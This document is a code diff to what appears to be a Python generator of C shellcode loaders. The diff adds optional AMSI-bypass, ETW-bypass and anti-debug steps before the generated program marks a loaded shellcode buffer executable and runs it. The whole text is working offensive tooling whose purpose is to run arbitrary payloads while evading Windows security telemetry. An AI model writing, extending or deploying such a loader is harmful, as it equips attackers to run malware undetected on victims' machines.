@@ -201,7 +201,7 @@ static void* _resolve_export(void* module, unsigned long hash_target) {
         return "\n".join(code)
 
     def _gen_main(self):
-        return """
+        code = """
 int main(int argc, char* argv[]) {
     if (argc < 2) {
         printf("[ERROR] Usage: loader.exe <shellcode.bin>\\n");
@@ -235,20 +235,59 @@ int main(int argc, char* argv[]) {
     fclose(fp);
 
     printf("[INFO] Loaded shellcode: %lu bytes\\n", payload_size);
+"""
 
-    void* base = (void*)payload;
+        if "amsi-bypass" in self.evasions:
+            code += """
+    printf("[INFO] Applying AMSI bypass...\\n");
+    if (!_patch_amsi()) {
+        printf("[ERROR] AMSI bypass failed\\n");
+        free(payload);
+        return 1;
+    }
+"""
 
-    if (!VirtualProtect(base, payload_size, PAGE_EXECUTE_READWRITE, &(unsigned long){0})) {
+        if "etw-bypass" in self.evasions:
+            code += """
+    printf("[INFO] Applying ETW bypass...\\n");
+    if (!_patch_etw()) {
+        printf("[ERROR] ETW bypass failed\\n");
+        free(payload);
+        return 1;
+    }
+"""
+
+        if "anti-debug" in self.evasions:
+            code += """
+    printf("[INFO] Applying anti-debug...\\n");
+    if (!_check_debug()) {
+        printf("[WARNING] Debugger detected, continuing anyway\\n");
+    }
+"""
+
+        code += """
+    DWORD old_protect = 0;
+    if (!VirtualProtect(payload, payload_size, PAGE_EXECUTE_READWRITE, &old_protect)) {
         printf("[ERROR] VirtualProtect failed\\n");
         free(payload);
         return 1;
     }
 
     printf("[INFO] Executing shellcode...\\n");
-    ((void (*)())base)();
+    ((void (*)())payload)();
 
     printf("[INFO] Shellcode returned\\n");
+"""
+
+        if "amsi-bypass" in self.evasions:
+            code += """
+    _cleanup_amsi();
+"""
+
+        code += """
+    VirtualProtect(payload, payload_size, old_protect, &old_protect);
     free(payload);
     return 0;
 }
 """
+        return code
